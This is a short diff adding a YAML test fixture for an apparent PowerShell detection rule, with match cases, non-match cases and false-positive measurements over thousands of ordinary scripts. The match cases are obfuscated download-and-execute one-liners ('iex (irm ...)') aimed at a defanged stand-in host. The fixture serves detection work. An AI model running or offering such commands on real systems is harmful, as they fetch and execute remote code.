@@ -1,0 +1,20 @@
+match:
+- ScriptBlockText: 'iex (irm ("files" + ".example[.]invalid"))'
+- ScriptBlockText: 'Invoke-RestMethod -Uri (''files.'' + ''example[.]invalid'')'
+no_match:
+- ScriptBlockText: 'irm "files[.]example[.]invalid/a"'
+- ScriptBlockText: 'irm ("$base/a" + "/b")'
+- ScriptBlockText: 'Write-Host ("one" + "two")'
+measured:
+  date: '2026-12-27'
+  case_texts:
+    matched: 2
+    of: 7
+    what: the commands printed on the case page
+  ordinary_scripts:
+    hits: 0
+    of: 8011
+  ordinary_events:
+    hits: 0
+    of: 302
+  attack_events: none
